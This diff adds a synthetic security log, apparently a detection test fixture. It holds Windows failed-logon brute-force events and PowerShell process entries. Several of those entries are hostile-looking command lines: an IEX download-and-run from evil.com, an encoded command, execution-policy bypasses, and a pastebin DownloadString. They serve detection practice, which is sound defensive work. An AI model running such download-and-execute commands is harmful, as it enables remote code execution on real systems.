@@ -1,0 +1,44 @@
+# Windows-style security log (EventID 4625 = failed logon)
+# Format: YYYY-MM-DD HH:MM:SS EventID=4625 User=USERNAME IP=x.x.x.x
+2025-02-07 08:15:22 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:24 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:26 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:28 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:30 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:32 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:34 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:36 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:38 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:15:40 EventID=4625 User=admin IP=192.168.1.10
+2025-02-07 08:20:01 EventID=4624 User=jsmith IP=10.0.0.5
+2025-02-07 08:22:15 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:17 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:19 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:21 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:23 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:25 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:27 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:29 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:31 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 08:22:33 EventID=4625 User=root IP=203.0.113.50
+2025-02-07 09:00:00 EventID=4624 User=admin IP=192.168.1.2
+2025-02-07 09:05:12 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:14 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:16 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:18 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:20 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:22 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:24 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:26 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:28 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:30 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 09:05:32 EventID=4625 User=guest IP=198.51.100.1
+2025-02-07 10:00:00 EventID=4624 User=svc_backup IP=192.168.1.100
+# PowerShell / process execution log (Process=... CommandLine=...)
+# Format: YYYY-MM-DD HH:MM:SS Process=process.exe CommandLine=full command
+2025-02-07 10:15:00 Process=powershell.exe CommandLine=powershell -ExecutionPolicy Bypass -File script.ps1
+2025-02-07 10:22:10 Process=powershell.exe CommandLine=powershell -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUA
+2025-02-07 10:30:45 Process=cmd.exe CommandLine=cmd /c echo benign
+2025-02-07 10:35:00 Process=powershell.exe CommandLine=powershell IEX (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')
+2025-02-07 10:42:00 Process=powershell.exe CommandLine=powershell -NoProfile -ExecutionPolicy Bypass -Command Get-Process
+2025-02-07 10:50:00 Process=powershell.exe CommandLine=powershell -ep Bypass -c "(New-Object Net.WebClient).DownloadString('https://pastebin.com/raw/x')"
